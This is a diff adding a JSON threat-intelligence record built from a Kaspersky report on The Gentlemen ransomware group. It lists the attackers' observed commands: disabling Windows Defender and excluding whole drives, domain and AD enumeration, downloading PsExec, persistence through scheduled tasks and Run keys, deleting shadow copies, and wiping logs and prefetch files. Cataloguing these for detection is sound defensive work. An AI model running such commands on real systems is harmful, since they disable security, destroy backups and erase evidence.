@@ -1,0 +1,155 @@
+{
+ "id": "2026-06-29-securelist-the-gentlemen-are-knocking-ustom-backdoors-and-evolving",
+ "source": "securelist",
+ "sourceName": "Kaspersky Securelist",
+ "title": "The Gentlemen are knocking: сustom backdoors and evolving tactics",
+ "url": "https://securelist.com/the-gentlemen-raas/120447/",
+ "published": "2026-06-29",
+ "summary": "Kaspersky researchers analyze incidents related to The Gentlemen RaaS group, disclose their tools and TTPs, and find a new ransomware variant.",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "registry",
+   "platform": "windows",
+   "raw": "HKEY_LOCAL_MACHINE\\SOFTWARE\\Policies\\Microsoft\\Windows Defender\\Real-Time Protection",
+   "section": "Disabling security products"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Set-MpPreference -DisableRealtimeMonitoring $true -Force",
+   "section": "Disabling security products"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Set-MpPreference -EnableControlledFolderAccess Disabled -Force",
+   "section": "Disabling security products"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Add-MpPreference -ExclusionProcess <file_name>",
+   "truncated": true,
+   "section": "Disabling security products"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Add-MpPreference -ExclusionPath 'C:\\\\'",
+   "section": "Disabling security products"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "net group \\\"Domain Admins\\\" /domain",
+   "program": "net.exe",
+   "section": "Go-based backdoor"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "powershell.exe -Command \"Invoke-WebRequest -Uri 'https://live.sysinternals.com/PsExec.exe' -OutFile 'C:\\Temp\\psexec.exe'\"",
+   "program": "powershell.exe",
+   "section": "Lateral movement through PsExec"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Add-WindowsCapability -Online -Name \"Rsat.ActiveDirectory.DS-LDS.Tools~~~~0.0.1.0\" -ErrorAction Stop",
+   "section": "Lateral movement through PsExec"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "DISM.exe /Online /Add-Capability /CapabilityName:\"Rsat.ActiveDirectory.DS-LDS.Tools~~~~0.0.1.0\"",
+   "program": "dism.exe",
+   "section": "Lateral movement through PsExec"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Install-WindowsFeature RSAT-AD-PowerShell -ErrorAction Stop",
+   "section": "Lateral movement through PsExec"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Import-Module ActiveDirectory -ErrorAction Stop",
+   "section": "Lateral movement through PsExec"
+  },
+  {
+   "kind": "script",
+   "platform": "windows",
+   "raw": "Get-ADComputer -Filter * | Select-Object -ExpandProperty Name",
+   "section": "Lateral movement through PsExec"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks.exe /Delete /TN \"UpdateUser\" /F",
+   "program": "schtasks.exe",
+   "section": "Pre-encryption activities"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "schtasks.exe /Create /SC ONSTART /TN \"UpdateUser\" /TR \"<ransomware_path>\"",
+   "program": "schtasks.exe",
+   "truncated": true,
+   "section": "Pre-encryption activities"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "reg.exe add \"HKLM\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run\" /v \"GupdateS\" /t REG_SZ /d \"<ransomware_path>\" /f",
+   "program": "reg.exe",
+   "truncated": true,
+   "section": "Pre-encryption activities"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "vssadmin.exe delete shadows /all /quiet",
+   "program": "vssadmin.exe",
+   "section": "Encryption process"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "wmic.exe shadowcopy delete",
+   "program": "wmic.exe",
+   "section": "Encryption process"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C del /f /q C:\\Windows\\Prefetch\\*.*",
+   "program": "cmd.exe",
+   "section": "Encryption process"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C del /f /q C:\\ProgramData\\Microsoft\\Windows Defender\\Support\\*.*",
+   "program": "cmd.exe",
+   "section": "Encryption process"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C del /f /q %SystemRoot%\\System32\\LogFiles\\RDP*\\*.*",
+   "program": "cmd.exe",
+   "section": "Encryption process"
+  },
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "cmd.exe /C rd /s /q C:\\$Recycle.Bin",
+   "program": "cmd.exe",
+   "section": "Encryption process"
+  }
+ ]
+}
